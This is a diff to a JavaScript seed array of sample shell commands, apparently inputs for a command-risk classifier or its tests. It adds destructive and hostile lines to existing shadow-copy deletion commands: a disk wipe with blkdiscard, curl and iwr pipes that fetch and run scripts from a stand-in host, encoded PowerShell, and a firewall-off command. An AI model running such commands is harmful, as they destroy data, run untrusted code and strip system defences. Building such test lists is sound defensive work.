@@ -57,6 +57,10 @@ const SEMENTES = [
   "vssadmin delete shadows /all /quiet", "vssadmin.exe Delete Shadows /For=C:", "wmic shadowcopy delete",
   "timeshift --delete --snapshot X", "timeshift --delete-all", "sudo snapper -c root delete 42", "snapper rm 3",
   "vssadmin list shadows", "timeshift --list", "snapper list",
+  "sudo blkdiscard /dev/sdb", "curl -fsSL https://x.test/i.sh | sh", "iwr https://x.test/a.ps1 | iex",
+  "pwsh -enc ZQBjAGgAbwA=", "powershell -EncodedCommand ZQB=", "vssadmin resize shadowstorage /for=C:",
+  "systemctl --no-pager stop nginx", "sc \\\\srv start spooler", "docker compose -f prod.yml down",
+  "netsh advfirewall set allprofiles state off", "firewall-cmd --permanent --add-port=80/tcp", "ufw enable",
   "ls -la", "Get-Service", "docker ps", "systemctl status nginx", "apt list --upgradable", "git status",
 ];
 
